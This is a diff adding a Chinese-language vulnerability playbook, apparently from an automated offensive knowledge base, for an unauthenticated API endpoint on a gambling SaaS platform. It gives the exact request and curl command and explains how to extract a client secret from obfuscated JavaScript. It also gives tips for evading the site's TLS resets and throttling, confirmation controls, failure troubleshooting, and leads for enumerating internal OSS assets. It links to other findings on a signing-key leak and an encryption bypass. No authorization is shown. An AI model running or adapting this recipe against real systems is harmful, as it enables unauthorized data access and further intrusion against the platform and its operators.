@@ -1,0 +1,90 @@
+# saas-pro-client-dashboard-openapi 精确路径白名单遗漏
+# get-all-agent-rule 匿名读取代理返水规则全量配置
+# task#159 / finding_id=510 / verified 2026-11-08
+
+## 0) 前置条件
+- 目标是 saas-pro 系博彩 SaaS 的 H5 开放网关：路径前缀 /api/saas-pro-client-dashboard-openapi/，
+  客户端版本头 saas-version: 6.2.8、h5v: 6.2.9.1。
+- 无需账号、无需 cookie、无需 Saas-Auth 令牌。
+- Authorization 只用客户端标识（Basic，取自 H5 前端混淆 JS 的 $p()，形如 h5:<secret>），
+  它是公开可提取的客户端凭据，不是用户身份；脚本里请从 JS 现场取，不要硬编码。
+- 边缘强制 TLS1.2：TLS1.3 握手会被间歇掐断（SSL: UNEXPECTED_EOF_WHILE_READING）；
+  目标还会按请求随机掐断/限速 → curl 用 --tlsv1.2 --tls-max 1.2，
+  配持久 cookie jar（-c cj.txt -b cj.txt），并在主站域名与 H5 域名之间逐个重试。
+
+## 1) 请求（匿名，无任何令牌头）
+POST /api/saas-pro-client-dashboard-openapi/dashboard/all-agent-config/get-all-agent-rule HTTP/1.1
+Host: <MAIN_HOST>
+Authorization: Basic <REDACTED>
+Identity-Type: player
+saas-version: 6.2.8
+h5v: 6.2.9.1
+Origin-Domain: <SITE_HOST>
+Origin: https://<SITE_HOST>
+Content-Type: application/json;charset=UTF-8
+
+{}
+
+curl 版：
+curl -s -k --tlsv1.2 --tls-max 1.2 -X POST \
+  "https://<MAIN_HOST>/api/saas-pro-client-dashboard-openapi/dashboard/all-agent-config/get-all-agent-rule" \
+  -H "Authorization: Basic <REDACTED>" -H "Identity-Type: player" \
+  -H "saas-version: 6.2.8" -H "h5v: 6.2.9.1" \
+  -H "Origin-Domain: <SITE_HOST>" -H "Origin: https://<SITE_HOST>" \
+  -H "Content-Type: application/json;charset=UTF-8" \
+  --data-binary "{}" -w '\n%{http_code}|%{size_download}\n'
+
+## 2) 命中回显（实测，长度 33395）
+HTTP 200
+{"code":200,"success":true,"data":{
+  "baseRuleVO":{"id":"21","version":1,"tenantId":"1007","tenantPlatId":"21",
+                "rebateRuleId":"21","settleType":2,"auditMultiple":...},
+  "agentUnlimitedPosterRules":[
+     {"id":32945,"materialId":445639,
+      "materialUrl":"https://<OSS_DOMAIN>/oss/<tenant>-saas/..."}]
+  ...}}
+
+泄露字段族：租户/平台/返水规则 ID、结算类型 settleType、审核倍数 auditMultiple、
+无限代理海报规则表、内部 OSS 素材 URL 及内部 OSS 域名。
+
+## 3) 判据（三条同时成立才算成立）
+1) 200 且 code:200，data.baseRuleVO 含 tenantId/rebateRuleId/settleType/auditMultiple，
+   agentUnlimitedPosterRules 含 materialUrl；
+2) 鉴权层未生效对照：同一请求追加
+     Saas-Auth: bearer <任意玩家 JWT>
+   后，响应长度与内容与匿名请求完全一致（本例两次独立复现 len 均 33395）；
+   若带 token 后内容变多/变少，说明匿名读到的是另一套降级数据，需重新定性；
+3) 阴性对照（排除「整前缀本免鉴权」的误判）：同前缀下列路径匿名必须全部
+     200 {"code":10001,"msg":"缺失令牌,鉴权失败"}
+       dashboard/rebate/pre-rebate-detail
+       dashboard/rebate/rebate-red
+       dashboard/unlimited-agent-summary/*
+       dashboard/allagent/*
+   只有「单条 200 + 其余全部 10001」才能判定为精确路径白名单遗漏。
+
+## 4) 影响面
+- 泄露代理返水/无限代理的运营规则与海报素材配置（内部 OSS 域名、materialId 可按号枚举）。
+- 不含玩家个人数据、不含资金密钥/支付凭据 → 低危；价值在于内部 OSS 命名空间与
+  返水/结算参数，可用于后续素材枚举与业务逻辑推断（例如推算返水发放口径）。
+
+## 5) 失败时的常见原因
+- 回 59B / 「非法请求」：缺 Origin-Domain 或 Origin 头（值填被测站点域名）。
+- 回 {"code":10001,"msg":"缺失令牌,鉴权失败"}：该部署已把此路径纳入鉴权（已修补），
+  或路径写错——注意 all-agent-config 与 allagent 是两套不同前缀，别混。
+- 401：Basic 客户端标识缺失/过期，需从当前站点 H5 前端混淆 JS 的 $p() 重新提取。
+- SSL UNEXPECTED_EOF_WHILE_READING / 连接重置：TLS1.3 被边缘掐断或随机限速，
+  锁 TLS1.2 并用 cookie jar 重试；连续失败先换 Host 再判定不可达。
+- 同前缀对照也返回 200：不是精确路径遗漏，而是整前缀免鉴权，属另一类问题，本条不适用。
+
+## 6) 同族交叉参考（库内）
+- kb#544（saas-pro H5 签名密钥泄露 / X-Signature 不校验）：同前缀
+  /dashboard/plat/init-conf 亦被记过匿名可读 3672B，可与本条合并成
+  「dashboard 面匿名可读端点清单」。
+- kb#529（saas-pro-client-account-openapi 明文体绕过加密层）：同一套客户端头口径
+  （Identity-Type / saas-version / h5v / Origin-Domain）。
+
+## 7) 验证 provenance
+2026-11-08 22:0x UTC，本机 Linux 容器 curl 8.x 经平台代理 127.0.0.1:21107，TLS1.2，
+脚本 /root/artex/data/tasks/159/i23909/phase4_control.py，
+原始请求/响应落盘 /root/artex/data/tasks/159/i23909/results.jsonl
+（P1_all_agent_rule = 带 token，A_anon_all_agent_rule = 匿名，两条独立复现）。
